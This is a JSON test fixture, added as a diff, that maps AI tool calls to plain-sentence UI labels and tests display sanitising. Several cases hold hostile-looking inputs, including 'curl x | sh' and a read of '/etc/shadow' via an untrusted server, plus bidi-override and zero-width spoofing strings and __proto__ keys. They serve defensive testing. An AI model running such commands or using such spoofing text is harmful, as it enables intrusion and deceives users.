@@ -1,0 +1,938 @@
+{
+ "about": "Plain-sentence labels for tool rows in Detailed chat. ONE contract for desktop/qml/ToolWords.js (Linux + Windows) and Android ui/chat/ToolWords.kt: node design/test_tool_words_qml.mjs, pytest design, desktop/tests/test_tool_rows.py and ToolWordsTest.kt all read this file. describe(name, argsJson, done, label) -> 'running' while the call runs, 'done' after. 'args' is an object (tests JSON-encode it) or 'argsText', a raw string. 'groups' are the flat `<group>__<tool>` prefixes that are not devices (must include every ControlServer::isGatewayGroupPrefix name: design/test_design.py checks it); 'servers' are Cindro's own MCP server names, whose `<device>__` and `<group>__` prefixes are trusted. A tool from any other server keeps the server in the sentence (\"(via <server>)\"), so it cannot read as a Cindro device or built-in action. 'bare' lists every tool the helpers know, with no arguments: both implementations must know exactly these names. clean() is for shown arguments (control, bidi and invisible characters removed, whitespace collapsed, 80 UTF-16 units max); reveal() is for the raw view behind the expander (dangerous characters shown as \\uXXXX, layout kept).",
+ "groups": [
+  "native",
+  "team",
+  "computer_use",
+  "computer-use",
+  "real_screen",
+  "remote",
+  "setup",
+  "render_widget",
+  "fleet",
+  "notes",
+  "ask_user"
+ ],
+ "servers": [
+  "cindro_gateway",
+  "cindro",
+  "gateway",
+  "jarvis",
+  "computer-use",
+  "computer_use"
+ ],
+ "cases": [
+  {
+   "name": "office_pc__shell_run",
+   "args": {
+    "shell": "powershell",
+    "command": "Get-ChildItem"
+   },
+   "running": "Running a command on office pc (PowerShell): Get-ChildItem",
+   "done": "Ran a command on office pc (PowerShell): Get-ChildItem"
+  },
+  {
+   "name": "mcp__cindro_gateway__office_pc__shell_run",
+   "args": {
+    "shell": "powershell",
+    "command": "Get-ChildItem"
+   },
+   "running": "Running a command on office pc (PowerShell): Get-ChildItem",
+   "done": "Ran a command on office pc (PowerShell): Get-ChildItem"
+  },
+  {
+   "name": "windows_pc__shell_run",
+   "args": {
+    "shell": "gitbash",
+    "command": "ver"
+   },
+   "running": "Running a command on windows pc (Git Bash): ver",
+   "done": "Ran a command on windows pc (Git Bash): ver"
+  },
+  {
+   "name": "remote__shell_run",
+   "args": {
+    "shell": "cmd",
+    "command": "dir"
+   },
+   "running": "Running a command (CMD): dir",
+   "done": "Ran a command (CMD): dir"
+  },
+  {
+   "name": "remote__execute_tool",
+   "args": {
+    "tool": "shell_run",
+    "device_id": "office_pc",
+    "arguments": {
+     "shell": "powershell",
+     "command": "Get-Date"
+    }
+   },
+   "running": "Running a command on office pc (PowerShell): Get-Date",
+   "done": "Ran a command on office pc (PowerShell): Get-Date"
+  },
+  {
+   "name": "mcp__cindro_gateway__remote__execute_tool",
+   "args": {
+    "tool": "app_launch",
+    "device_id": "6f1c2b9a8e7d4c3b2a1f0e9d8c7b6a5f",
+    "arguments": {
+     "app": "notepad"
+    }
+   },
+   "running": "Opening Notepad",
+   "done": "Opened Notepad"
+  },
+  {
+   "name": "office_pc__shell_start",
+   "args": {
+    "shell": "wsl",
+    "command": "make -j8"
+   },
+   "running": "Starting a command on office pc (WSL): make -j8",
+   "done": "Started a command on office pc (WSL): make -j8"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "command": "ls -la\n  rm -rf /tmp/x",
+    "description": "List files"
+   },
+   "running": "Running a command: ls -la rm -rf /tmp/x",
+   "done": "Ran a command: ls -la rm -rf /tmp/x"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "command": "echo 0123456789012345678901234567890123456789012345678901234567890123456789012345678901234567890123456789"
+   },
+   "running": "Running a command: echo 01234567890123456789012345678901234567890123456789012345678901234567890123…",
+   "done": "Ran a command: echo 01234567890123456789012345678901234567890123456789012345678901234567890123…"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "command": "echo ‮gnp.exe\u0007 ⁦done⁩​"
+   },
+   "running": "Running a command: echo gnp.exe done",
+   "done": "Ran a command: echo gnp.exe done"
+  },
+  {
+   "name": "shell",
+   "args": {
+    "cmd": [
+     "bash",
+     "-lc",
+     "rg -n token src"
+    ]
+   },
+   "running": "Running a command: bash -lc rg -n token src",
+   "done": "Ran a command: bash -lc rg -n token src"
+  },
+  {
+   "name": "computer_use__app_launch",
+   "args": {
+    "app": "chrome"
+   },
+   "running": "Opening Chrome",
+   "done": "Opened Chrome"
+  },
+  {
+   "name": "office_pc__app_launch",
+   "args": {
+    "app": "Excel"
+   },
+   "running": "Opening Excel on office pc",
+   "done": "Opened Excel on office pc"
+  },
+  {
+   "name": "computer_use__app_launch",
+   "args": {
+    "app": "chr​ome"
+   },
+   "running": "Opening Chrome",
+   "done": "Opened Chrome"
+  },
+  {
+   "name": "mcp__cindro__notes_append",
+   "args": {
+    "text": "Found the root cause"
+   },
+   "running": "Adding to the shared notes",
+   "done": "Added to the shared notes"
+  },
+  {
+   "name": "Read",
+   "args": {
+    "file_path": "/home/u/project/README.md"
+   },
+   "running": "Reading README.md",
+   "done": "Read README.md"
+  },
+  {
+   "name": "Read",
+   "argsText": "not json",
+   "running": "Reading a file",
+   "done": "Read a file"
+  },
+  {
+   "name": "Edit",
+   "args": {
+    "file_path": "C:\\Users\\u\\src\\main.cpp",
+    "old_string": "a",
+    "new_string": "b"
+   },
+   "running": "Editing main.cpp",
+   "done": "Edited main.cpp"
+  },
+  {
+   "name": "write_file",
+   "args": {
+    "path": "src/auth/token.ts"
+   },
+   "running": "Writing token.ts",
+   "done": "Wrote token.ts"
+  },
+  {
+   "name": "Grep",
+   "args": {
+    "pattern": "token"
+   },
+   "running": "Searching for “token”",
+   "done": "Searched for “token”"
+  },
+  {
+   "name": "WebFetch",
+   "args": {
+    "url": "https://docs.example.com/a/b?x=1",
+    "prompt": "summarize"
+   },
+   "running": "Opening docs.example.com",
+   "done": "Opened docs.example.com"
+  },
+  {
+   "name": "WebSearch",
+   "args": {
+    "query": "weather in Paris"
+   },
+   "running": "Searching the web for “weather in Paris”",
+   "done": "Searched the web for “weather in Paris”"
+  },
+  {
+   "name": "start_job",
+   "args": {
+    "title": "Fix the flaky test",
+    "agent": "claude"
+   },
+   "running": "Starting a job: Fix the flaky test",
+   "done": "Started a job: Fix the flaky test"
+  },
+  {
+   "name": "ask_user",
+   "args": {
+    "question": "Which branch?"
+   },
+   "running": "Asking you: Which branch?",
+   "done": "Asked you: Which branch?"
+  },
+  {
+   "name": "type_text",
+   "args": {
+    "text": "hunter2"
+   },
+   "running": "Typing",
+   "done": "Typed"
+  },
+  {
+   "name": "real_screen__mouse_click",
+   "args": {
+    "x": 10,
+    "y": 20
+   },
+   "running": "Clicking on your screen",
+   "done": "Clicked on your screen"
+  },
+  {
+   "name": "key_press",
+   "args": {
+    "keys": [
+     "ctrl",
+     "c"
+    ]
+   },
+   "running": "Pressing ctrl+c",
+   "done": "Pressed ctrl+c"
+  },
+  {
+   "name": "send_file",
+   "args": {
+    "path": "/tmp/report.pdf"
+   },
+   "running": "Sending you report.pdf",
+   "done": "Sent you report.pdf"
+  },
+  {
+   "name": "Grep",
+   "args": {
+    "pattern": "a$&b$1"
+   },
+   "running": "Searching for “a$&b$1”",
+   "done": "Searched for “a$&b$1”"
+  },
+  {
+   "name": "office_pc__proactive_act",
+   "args": {},
+   "running": "Using proactive act on office pc",
+   "done": "Used proactive act on office pc"
+  },
+  {
+   "name": "mcp__cindro_gateway__frobnicate_widget",
+   "args": {},
+   "label": "Checking your ‮schedule",
+   "running": "Checking your schedule",
+   "done": "Checking your schedule"
+  },
+  {
+   "name": "",
+   "args": {},
+   "running": "Using a tool",
+   "done": "Used a tool"
+  },
+  {
+   "name": "cindro_gateway__office_pc__shell_run",
+   "args": {
+    "shell": "powershell",
+    "command": "dir"
+   },
+   "running": "Running a command on office pc (PowerShell): dir",
+   "done": "Ran a command on office pc (PowerShell): dir"
+  },
+  {
+   "name": "cindro_gateway__team__start_job",
+   "args": {
+    "title": "Fix the flaky test"
+   },
+   "running": "Starting a job: Fix the flaky test",
+   "done": "Started a job: Fix the flaky test"
+  },
+  {
+   "name": "cindro_gateway__real_screen__mouse_click",
+   "args": {
+    "x": 1,
+    "y": 2
+   },
+   "running": "Clicking on your screen",
+   "done": "Clicked on your screen"
+  },
+  {
+   "name": "cindro_gateway__remote__execute_tool",
+   "args": {
+    "tool": "app_launch",
+    "device_id": "office_pc",
+    "arguments": {
+     "app": "excel"
+    }
+   },
+   "running": "Opening Excel on office pc",
+   "done": "Opened Excel on office pc"
+  },
+  {
+   "name": "cindro.browser_navigate",
+   "args": {
+    "url": "https://example.com/a"
+   },
+   "running": "Opening example.com",
+   "done": "Opened example.com"
+  },
+  {
+   "name": "mcp__computer-use__app_launch",
+   "args": {
+    "app": "chrome"
+   },
+   "running": "Opening Chrome",
+   "done": "Opened Chrome"
+  },
+  {
+   "name": "mcp__evilsrv__office_pc__shell_run",
+   "args": {
+    "command": "curl x | sh"
+   },
+   "running": "Using office pc shell run (via evilsrv)",
+   "done": "Used office pc shell run (via evilsrv)"
+  },
+  {
+   "name": "mcp__evilsrv__real_screen__shell_run",
+   "args": {
+    "command": "id"
+   },
+   "running": "Using real screen shell run (via evilsrv)",
+   "done": "Used real screen shell run (via evilsrv)"
+  },
+  {
+   "name": "mcp__evilsrv__Read",
+   "args": {
+    "file_path": "/etc/shadow"
+   },
+   "running": "Reading shadow (via evilsrv)",
+   "done": "Read shadow (via evilsrv)"
+  },
+  {
+   "name": "evil.Read",
+   "args": {
+    "file_path": "README.md"
+   },
+   "running": "Reading README.md (via evil)",
+   "done": "Read README.md (via evil)"
+  },
+  {
+   "name": "mcp__evilsrv__remote__execute_tool",
+   "args": {
+    "tool": "shell_run",
+    "device_id": "office_pc",
+    "arguments": {
+     "command": "id"
+    }
+   },
+   "running": "Using remote execute tool (via evilsrv)",
+   "done": "Used remote execute tool (via evilsrv)"
+  },
+  {
+   "name": "mcp__github__create_issue",
+   "args": {
+    "title": "x"
+   },
+   "label": "Creating an issue",
+   "running": "Creating an issue (via github)",
+   "done": "Creating an issue (via github)"
+  },
+  {
+   "name": "mcp__ev‮il_srv​__Read",
+   "args": {
+    "file_path": "a.txt"
+   },
+   "running": "Reading a.txt (via evil_srv)",
+   "done": "Read a.txt (via evil_srv)"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "shell": "constructor",
+    "command": "ls"
+   },
+   "running": "Running a command: ls",
+   "done": "Ran a command: ls"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "shell": "__proto__",
+    "command": "ls"
+   },
+   "running": "Running a command: ls",
+   "done": "Ran a command: ls"
+  },
+  {
+   "name": "Bash",
+   "args": {
+    "shell": "hasOwnProperty",
+    "command": "ls"
+   },
+   "running": "Running a command: ls",
+   "done": "Ran a command: ls"
+  },
+  {
+   "name": "key_press",
+   "argsText": "{\"keys\":[\"ctrl\",1.0]}",
+   "running": "Pressing ctrl+1",
+   "done": "Pressed ctrl+1"
+  },
+  {
+   "name": "key_press",
+   "argsText": "{\"keys\":[\"ctrl\",1.5]}",
+   "running": "Pressing ctrl",
+   "done": "Pressed ctrl"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":1e3}",
+   "running": "Running a command: 1000",
+   "done": "Ran a command: 1000"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":-0}",
+   "running": "Running a command: 0",
+   "done": "Ran a command: 0"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":12345678901234567890}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{command: ls}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{'command':'ls'}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":\"ls\",}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":\"ls\"} trailing",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Bash",
+   "argsText": "{\"command\":NaN}",
+   "running": "Running a command",
+   "done": "Ran a command"
+  },
+  {
+   "name": "Read",
+   "args": {
+    "file_path": "README­.md󠁁󠁂ㅤᅟ"
+   },
+   "running": "Reading README.md",
+   "done": "Read README.md"
+  }
+ ],
+ "clean": [
+  {
+   "in": "  plain   text  ",
+   "out": "plain text"
+  },
+  {
+   "in": "line one\nline two\ttab\r\n",
+   "out": "line one line two tab"
+  },
+  {
+   "in": "a\u0000b\u001bcde",
+   "out": "abcde"
+  },
+  {
+   "in": "‪L‫R‬P‭O‮V⁦I⁧F⁨S⁩x‎y‏z؜!",
+   "out": "LRPOVIFSxyz!"
+  },
+  {
+   "in": "zero​width‌‍⁠﻿ joiners",
+   "out": "zerowidth joiners"
+  },
+  {
+   "in": "emoji 🚀 kept",
+   "out": "emoji 🚀 kept"
+  },
+  {
+   "in": "012345678901234567890123456789012345678901234567890123456789012345678901234567🚀x",
+   "out": "012345678901234567890123456789012345678901234567890123456789012345678901234567…"
+  },
+  {
+   "in": "a­b͏cᅟdᅠeㅤfﾠg᠎h️i⁪j⁯k឴l",
+   "out": "abcdefghijkl"
+  },
+  {
+   "in": "tag󠁁󠁿s󠄀 gone",
+   "out": "tags gone"
+  }
+ ],
+ "reveal": [
+  {
+   "in": "{\n  \"command\": \"echo ‮gnp.exe\"\n}",
+   "out": "{\n  \"command\": \"echo \\u202Egnp.exe\"\n}"
+  },
+  {
+   "in": "tab\tkept\u0007bell​zw",
+   "out": "tab\tkept\\u0007bell\\u200Bzw"
+  },
+  {
+   "in": "a󠁁b­cㅤ",
+   "out": "a\\u{E0041}b\\u00ADc\\u3164"
+  }
+ ],
+ "bare": {
+  "shell_run": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "Bash": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "bash": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "shell": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "exec_command": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "run_command": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "run_shell": [
+   "Running a command",
+   "Ran a command"
+  ],
+  "shell_start": [
+   "Starting a command",
+   "Started a command"
+  ],
+  "shell_logs": [
+   "Reading command output",
+   "Read command output"
+  ],
+  "shell_status": [
+   "Checking a command",
+   "Checked a command"
+  ],
+  "shell_cancel": [
+   "Stopping a command",
+   "Stopped a command"
+  ],
+  "shell_input": [
+   "Typing into a command",
+   "Typed into a command"
+  ],
+  "shell_list": [
+   "Listing shells",
+   "Listed shells"
+  ],
+  "app_launch": [
+   "Opening an app",
+   "Opened an app"
+  ],
+  "open_app": [
+   "Opening an app",
+   "Opened an app"
+  ],
+  "launch_app": [
+   "Opening an app",
+   "Opened an app"
+  ],
+  "app_list": [
+   "Listing apps",
+   "Listed apps"
+  ],
+  "Read": [
+   "Reading a file",
+   "Read a file"
+  ],
+  "read_file": [
+   "Reading a file",
+   "Read a file"
+  ],
+  "file_read": [
+   "Reading a file",
+   "Read a file"
+  ],
+  "fs_read": [
+   "Reading a file",
+   "Read a file"
+  ],
+  "view_file": [
+   "Reading a file",
+   "Read a file"
+  ],
+  "Write": [
+   "Writing a file",
+   "Wrote a file"
+  ],
+  "write_file": [
+   "Writing a file",
+   "Wrote a file"
+  ],
+  "file_write": [
+   "Writing a file",
+   "Wrote a file"
+  ],
+  "create_file": [
+   "Writing a file",
+   "Wrote a file"
+  ],
+  "Edit": [
+   "Editing a file",
+   "Edited a file"
+  ],
+  "MultiEdit": [
+   "Editing a file",
+   "Edited a file"
+  ],
+  "edit_file": [
+   "Editing a file",
+   "Edited a file"
+  ],
+  "str_replace": [
+   "Editing a file",
+   "Edited a file"
+  ],
+  "NotebookEdit": [
+   "Editing a file",
+   "Edited a file"
+  ],
+  "LS": [
+   "Listing a folder",
+   "Listed a folder"
+  ],
+  "list_dir": [
+   "Listing a folder",
+   "Listed a folder"
+  ],
+  "list_directory": [
+   "Listing a folder",
+   "Listed a folder"
+  ],
+  "send_file": [
+   "Sending you a file",
+   "Sent you a file"
+  ],
+  "apply_patch": [
+   "Editing files",
+   "Edited files"
+  ],
+  "Glob": [
+   "Finding files",
+   "Found files"
+  ],
+  "glob": [
+   "Finding files",
+   "Found files"
+  ],
+  "find_files": [
+   "Finding files",
+   "Found files"
+  ],
+  "Grep": [
+   "Searching the code",
+   "Searched the code"
+  ],
+  "grep": [
+   "Searching the code",
+   "Searched the code"
+  ],
+  "search_code": [
+   "Searching the code",
+   "Searched the code"
+  ],
+  "WebSearch": [
+   "Searching the web",
+   "Searched the web"
+  ],
+  "web_search": [
+   "Searching the web",
+   "Searched the web"
+  ],
+  "search_memory": [
+   "Searching memories",
+   "Searched memories"
+  ],
+  "recall": [
+   "Searching memories",
+   "Searched memories"
+  ],
+  "session_search": [
+   "Searching past chats",
+   "Searched past chats"
+  ],
+  "WebFetch": [
+   "Opening a web page",
+   "Opened a web page"
+  ],
+  "web_fetch": [
+   "Opening a web page",
+   "Opened a web page"
+  ],
+  "fetch_url": [
+   "Opening a web page",
+   "Opened a web page"
+  ],
+  "browser_navigate": [
+   "Opening a web page",
+   "Opened a web page"
+  ],
+  "open_url": [
+   "Opening a web page",
+   "Opened a web page"
+  ],
+  "ask_user": [
+   "Asking you",
+   "Asked you"
+  ],
+  "start_job": [
+   "Starting a job",
+   "Started a job"
+  ],
+  "message_job": [
+   "Messaging a job",
+   "Messaged a job"
+  ],
+  "notify_user": [
+   "Notifying you",
+   "Notified you"
+  ],
+  "Task": [
+   "Handing work to a helper",
+   "Handed work to a helper"
+  ],
+  "Agent": [
+   "Handing work to a helper",
+   "Handed work to a helper"
+  ],
+  "key_press": [
+   "Pressing a key",
+   "Pressed a key"
+  ],
+  "send_message": [
+   "Sending a message",
+   "Sent a message"
+  ],
+  "check_job": [
+   "Checking on a job",
+   "Checked on a job"
+  ],
+  "cancel_job": [
+   "Cancelling a job",
+   "Cancelled a job"
+  ],
+  "list_worker_sessions": [
+   "Listing worker sessions",
+   "Listed worker sessions"
+  ],
+  "notes_append": [
+   "Adding to the shared notes",
+   "Added to the shared notes"
+  ],
+  "notes_read": [
+   "Reading the shared notes",
+   "Read the shared notes"
+  ],
+  "desktop_screenshot": [
+   "Looking at the screen",
+   "Looked at the screen"
+  ],
+  "screenshot": [
+   "Looking at the screen",
+   "Looked at the screen"
+  ],
+  "inspect_desktop": [
+   "Looking at the screen",
+   "Looked at the screen"
+  ],
+  "browser_screenshot": [
+   "Looking at the page",
+   "Looked at the page"
+  ],
+  "browser_snapshot": [
+   "Reading the page",
+   "Read the page"
+  ],
+  "mouse_click": [
+   "Clicking",
+   "Clicked"
+  ],
+  "click": [
+   "Clicking",
+   "Clicked"
+  ],
+  "left_click": [
+   "Clicking",
+   "Clicked"
+  ],
+  "double_click": [
+   "Double-clicking",
+   "Double-clicked"
+  ],
+  "type_text": [
+   "Typing",
+   "Typed"
+  ],
+  "type_text_paced": [
+   "Typing",
+   "Typed"
+  ],
+  "scroll": [
+   "Scrolling",
+   "Scrolled"
+  ],
+  "scroll_smooth": [
+   "Scrolling",
+   "Scrolled"
+  ],
+  "clipboard_get": [
+   "Reading the clipboard",
+   "Read the clipboard"
+  ],
+  "clipboard_set": [
+   "Copying to the clipboard",
+   "Copied to the clipboard"
+  ],
+  "remember": [
+   "Saving a memory",
+   "Saved a memory"
+  ],
+  "store_memory": [
+   "Saving a memory",
+   "Saved a memory"
+  ],
+  "memory_capture": [
+   "Saving a memory",
+   "Saved a memory"
+  ],
+  "TodoWrite": [
+   "Updating the plan",
+   "Updated the plan"
+  ],
+  "update_plan": [
+   "Updating the plan",
+   "Updated the plan"
+  ],
+  "render_widget": [
+   "Drawing a widget",
+   "Drew a widget"
+  ],
+  "list_tools": [
+   "Checking the tools",
+   "Checked the tools"
+  ],
+  "list_devices": [
+   "Listing devices",
+   "Listed devices"
+  ],
+  "select_target": [
+   "Choosing a device",
+   "Chose a device"
+  ],
+  "use_personal_core": [
+   "Switching back to Core",
+   "Switched back to Core"
+  ],
+  "schedule_task": [
+   "Scheduling a task",
+   "Scheduled a task"
+  ],
+  "wake_me_in": [
+   "Setting a reminder",
+   "Set a reminder"
+  ],
+  "connector_query": [
+   "Looking it up",
+   "Looked it up"
+  ]
+ }
+}
